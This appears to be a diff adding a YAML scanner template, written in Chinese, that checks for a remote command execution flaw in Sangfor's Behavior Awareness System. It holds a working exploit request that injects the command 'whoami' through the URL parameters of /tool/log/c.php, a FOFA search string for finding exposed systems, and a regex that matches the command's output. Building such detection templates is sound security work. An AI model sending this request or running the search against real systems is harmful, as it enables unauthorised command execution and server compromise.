@@ -1,0 +1,57 @@
+Id:
+VulnIde: 'vuln-Tss-0855-2'
+Name: 'S6-1深信服-行为感知系统-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/tool/log/c.php?strip_slashes=system&host=whoami'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)(^|[^a-z0-9_:\\])(nt authority\\(?:system|local service|network service)|[a-z][a-z0-9_.-]{1,31}\\(?:administrator|admin|system|user|root|guest|www-data|nobody))( |$|[^a-z0-9_.\\-])'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】S6-1深信服-行为感知系统-RCE
+
+  漏洞描述：
+
+  深信服行为感知系统BA（Behavior Awareness System），是深信服上网行为管理的又一大颠覆式创新，它基于上网行为管理的海量上网日志，对用户行为特征进行深度建模分析，不断推出不同场景的行为感知应用，持续挖掘数据价值，帮助组织洞悉行为风险，简化运维管理。深信服行为感知系统/日志中心系统存在远程命令执行漏洞，攻击者通过漏洞可以上传木马文件，导致服务器失陷
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  **fofa：**body="isHighPerformance : !!SFIsHighPerformance,"
+
+  漏洞复现:
+
+  执行whoami，返回权限为system
+
+  GET /tool/log/c.php?strip_slashes=system&host=whoami HTTP/1.1Accept: *User-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64)Host: {{Hostname}}Connection: close
+
+  效果图:
+  【判定依据】响应体出现 Windows `whoami` 的输出结构（`域\用户名`，如 `nt authority\system`、`xx\administrator`）——命令执行结果回显，是硬证据。
+  【已知边界】已用正则限定到真实账户名格式；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-17420）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
